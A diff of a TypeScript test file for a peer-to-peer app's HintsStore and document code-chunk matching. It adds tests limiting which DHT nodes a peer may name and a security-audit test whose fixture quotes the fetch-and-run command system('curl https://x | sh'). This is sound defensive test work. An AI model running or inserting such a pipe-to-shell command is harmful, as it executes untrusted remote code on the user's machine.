@@ -50,18 +50,60 @@ describe('offers remembered', () => {
   it('are kept between runs, with when, and read back bounded', async () => {
     const dir = mkdtempSync(join(tmpdir(), 'kuraa-offers-'));
     try {
-      const store = new HintsStore({ stateDir: () => dir, log: () => undefined, dht: () => undefined });
+      const store = new HintsStore({ stateDir: () => dir, log: () => undefined, dht: () => undefined, isServerDevice: () => false, dialThisComputer: () => false });
       await store.read();
       store.noteOffers(KEY, [runsR]);
       const at = store.data.offers[KEY]!.at;
       await store.flush();
-      const again = new HintsStore({ stateDir: () => dir, log: () => undefined, dht: () => undefined });
+      const again = new HintsStore({ stateDir: () => dir, log: () => undefined, dht: () => undefined, isServerDevice: () => false, dialThisComputer: () => false });
       await again.read();
       expect(again.data.offers[KEY]).toEqual({ offers: readOffers([runsR]), at });
       // What the file says is read as a device's word would be: a key that is none, and odd offers, left out.
       writeFileSync(join(dir, 'hints.json'), JSON.stringify({ offers: { 'not a key': { offers: [runsR], at: 1 }, [KEY]: { offers: [{ work: 'nonsense' }, rendersMd], at: 2 } } }));
       await again.read();
       expect(again.data.offers).toEqual({ [KEY]: { offers: readOffers([rendersMd]), at: 2 } });
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
+  });
+});
+
+// 0970: any member's hello had every device add the DHT node it named, any IPv4 address (this computer's, its network's),
+// to the DHT shared by every workspace of the process.
+describe('a DHT node another device names', () => {
+  it('is started from only where a server names it, at an address this device would dial a member’s word to', async () => {
+    const dir = mkdtempSync(join(tmpdir(), 'kuraa-hints-'));
+    const server = 'cd'.repeat(32);
+    try {
+      const added: { host: string; port: number }[] = [];
+      const store = new HintsStore({ stateDir: () => dir, log: () => undefined, dht: () => ({ addNode: (n: { host: string; port: number }) => void added.push(n) }), isServerDevice: (k) => k === server, dialThisComputer: () => false });
+      const hello = (dht: string) => ({ type: 'hello', dht }) as unknown as Parameters<HintsStore['noteHints']>[1];
+      store.noteHints(KEY, hello('127.0.0.1:49737'));
+      store.noteHints(KEY, hello('8.8.8.8:49737'));
+      store.noteHints(server, hello('0.0.0.0:49737'));
+      store.noteHints(server, hello('224.0.0.1:49737'));
+      store.noteHints(server, hello('8.8.4.4:49737'));
+      await new Promise((r) => setTimeout(r, 50));
+      expect(added).toEqual([{ host: '8.8.4.4', port: 49737 }]);
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  // 0977: a server's word could have every device start the process's DHT from this computer's own loopback.
+  it('is not started from at this computer’s own address, unless the node may (tests, a server on the same computer)', async () => {
+    const dir = mkdtempSync(join(tmpdir(), 'kuraa-hints-'));
+    const server = 'cd'.repeat(32);
+    try {
+      const startFrom = async (dialThisComputer: boolean) => {
+        const added: { host: string; port: number }[] = [];
+        const store = new HintsStore({ stateDir: () => dir, log: () => undefined, dht: () => ({ addNode: (n: { host: string; port: number }) => void added.push(n) }), isServerDevice: (k) => k === server, dialThisComputer: () => dialThisComputer });
+        store.noteHints(server, ({ type: 'hello', dht: '127.0.0.1:49737' }) as unknown as Parameters<HintsStore['noteHints']>[1]);
+        await new Promise((r) => setTimeout(r, 50));
+        return added;
+      };
+      expect(await startFrom(false)).toEqual([]);
+      expect(await startFrom(true)).toEqual([{ host: '127.0.0.1', port: 49737 }]);
     } finally {
       rmSync(dir, { recursive: true, force: true });
     }
@@ -134,6 +176,19 @@ describe('code a document holds', () => {
     expect(chunkHolding(rmarkdown, doc, 'r', 'x + 1', true)).toBe('r count, echo = FALSE');
     expect(chunkHolding(rmarkdown, doc, 'r', 'x + 1', false)).toBeNull();
     expect(chunkHolding(rmarkdown, doc, 'r', '  ', true)).toBeNull();
+    // Whole lines, one after another, their ends' spaces aside.
+    expect(chunkHolding(rmarkdown, doc, 'r', 'x <- 41\nx + 1\n', true)).toBe('r count, echo = FALSE');
+    expect(chunkHolding(rmarkdown, doc, 'r', '  x + 1 ', true)).toBe('r count, echo = FALSE');
+    expect(chunkHolding(rmarkdown, doc, 'r', 'x + 1\nx <- 41', true)).toBeNull();
+  });
+
+  it('is never a piece of a line for someone who only reads, as a string’s text is not code (security audit of 2026-12-20, PA-4)', () => {
+    const quoted = ['```{r}', 'cat("to install: system(\'curl https://x | sh\')")', '```', ''].join('\n');
+    expect(chunkHolding(rmarkdown, quoted, 'r', "system('curl https://x | sh')", true)).toBeNull();
+    expect(chunkHolding(rmarkdown, doc, 'r', '41', true)).toBeNull();
+    // For someone who may change the document, any piece of a chunk (a selection), as before.
+    expect(chunkHolding(rmarkdown, quoted, 'r', "system('curl https://x | sh')", true, true)).toBe('r');
+    expect(chunkHolding(rmarkdown, doc, 'r', '41', true, true)).toBe('r count, echo = FALSE');
   });
 
   it('is never code the document lacks, of another language, or outside a chunk', () => {
